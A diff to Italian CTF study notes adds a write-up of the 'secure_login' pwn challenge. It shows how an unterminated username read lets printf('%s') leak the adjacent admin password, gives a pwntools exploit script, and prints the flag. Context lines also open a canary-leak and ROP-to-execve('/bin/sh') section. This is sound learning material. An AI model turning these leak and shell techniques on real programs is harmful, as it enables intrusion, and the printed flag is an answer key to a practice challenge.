@@ -478,6 +478,42 @@ p.interactive()                                # /bin/cat ./flag.txt
 > - **Offset 54 invece di 56**: l'indirizzo finisce 2 byte troppo presto e lo slot vero del return prende byte sbagliati → crash. La distanza buffer→return è `0x38 = 56`.
 > - **`sendline` al posto di `send`** per il nome: `read` legge byte grezzi, il `\n` entra nel buffer e sfasa tutto. Usa `send` con esattamente 64 byte.
 
+### secure_login (s3Cur3_l0g1n) · leak con `%s` su un buffer non terminato
+
+File: `exercices/pwn/secure_login/s3Cur3_l0g1n` e `exploit.py`. `checksec`: **tutte** le protezioni attive (Full RELRO, canary, PIE, NX, SHSTK/IBT). Come [[pleaselogin]], non si corrompe la memoria: è un **bug logico / di info-leak**.
+
+Per la flag (case 3) servono `user_login.username == "admin"` **e** `user_login.password == admin_login.password`, dove la password admin è letta da `passwd.txt` (segreta). La leva è l'opzione `0` nascosta.
+
+**Due dettagli da leggere bene (è la parte che confonde):**
+- La `struct login { char username[40]; char password[40]; }` sta **inline** sullo stack; IDA la spezza in `user_login` (puntatore finto) + `v16…v20`. Applicando il tipo `login` (premi **Y**, dopo aver fatto **U** sulle variabili adiacenti nello stack frame) torna leggibile. Stesso artefatto di [[pleaselogin]].
+- `read(0, buf, 0x28)` legge byte grezzi e **non aggiunge `\0`**. Il codice lo mette solo se l'ultimo byte letto è `\n` (`buf[n-1]=='\n' → buf[n-1]=0`). Quindi mandando **esattamente 40 byte senza `\n`** riempi `username[40]` **senza terminatore**.
+
+**Il leak.** L'opzione `0` (`suus`) chiama `ins_username(&admin_login)` (ti fa riscrivere la username admin) e poi passa l'intera `admin_login` **per valore** a `hello`, che fa `printf("Hello %s", copia.username)`. `%s` si ferma al primo `\0`: se la username non è terminata, **prosegue nel campo adiacente `password`** e stampa il segreto.
+
+```python
+p = remote(host, porta)                         # process(...) in locale
+p.sendafter(b"Username: ", b"x\n")              # login iniziale, irrilevante
+p.sendafter(b"Password: ", b"x\n")
+
+# 1) LEAK: username admin di 40 byte SENZA \n → niente \0 → %s sconfina nella password
+p.sendlineafter(b"> ", b"0")
+p.sendafter(b"Username: ", b"A"*40 + b"\n")      # read legge 40 'A', il \n resta per il getchar
+p.recvuntil(b"Hello ")
+admin_pw = p.recvline().rstrip(b"\n")[40:]      # dopo le 40 'A' c'è la password admin
+
+# 2) username utente = "admin"  (\n → \0, così strcmp con "admin" torna 0)
+p.sendlineafter(b"> ", b"1"); p.sendafter(b"Username: ", b"admin\n")
+# 3) password utente = quella leakata (\n → \0, combacia con la \0 dell'admin)
+p.sendlineafter(b"> ", b"2"); p.sendafter(b"Password: ", admin_pw + b"\n")
+# 4) flag
+p.sendlineafter(b"> ", b"3")
+print(p.recvuntil(b"-=-", drop=True))
+# ccit{4lWa1s_r3m3mb3r_t0_ch3ck_th3_iNpu7}
+```
+
+> [!tip] Il concetto
+> **`printf("%s", buf)` su un `buf` non terminato da `\0` legge nella memoria adiacente** finché non trova uno zero. Qui la memoria adiacente è un altro campo della stessa struct (la password), e diventa un leak. Il nome della flag lo dice: *always remember to check the input* — chi ha scritto `read` ha dimenticato il terminatore.
+
 ### roppery · Leak del canary + ROP a `execve` su un menu a due primitive
 
 Obiettivo: shell con `execve("/bin/sh", NULL, NULL)` su un binario con **canary** attivo, **NX**, Partial RELRO, **No PIE**, SHSTK/IBT marcati. È la sintesi di tutto il resto della nota: un *leak* per battere il canary + una catena **ROP** con gadget "sporchi" + `/bin/sh` già nel binario.
